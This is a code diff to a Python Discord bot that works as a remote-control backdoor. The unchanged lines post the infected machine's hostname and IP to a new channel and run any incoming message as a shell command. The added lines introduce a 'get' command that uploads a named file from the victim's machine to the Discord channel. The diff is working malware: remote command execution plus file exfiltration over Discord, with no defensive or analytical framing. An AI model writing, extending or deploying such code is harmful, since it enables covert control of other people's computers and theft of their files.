@@ -47,6 +47,25 @@ async def create_channel():
     hostname = execute_cmd("hostname").split("\n")[0]
     channel = await guild.create_text_channel(hostname)
     await channel.send(f"IP: {ip} | Time: {datetime.datetime.now()}")
+
+async def get_file(filename):
+    path = execute_cmd("pwd").split("\n")[-3]
+    file_path = path + "\\" + filename
+
+    if not channel:
+        print("No channel found")
+        return
+    
+    try:
+        await channel.send(
+            content="Here's your file!",
+            file=discord.File(file_path)
+        )
+        await channel.send(f"File sent to {channel.mention}!")
+    except discord.Forbidden:
+        await channel.send("I don't have permission to send files in that channel!")
+    except Exception as e:
+        await channel.send(f"Error: {e}")
     
 
 @client.event
@@ -69,6 +88,10 @@ async def on_message(message):
         return
 
     if message.author.bot:
+        return
+
+    if message.content.startswith("get"):
+        await get_file(message.content.split("get")[1].strip())
         return
 
     result = execute_cmd(message.content) or f'Command Executed.'
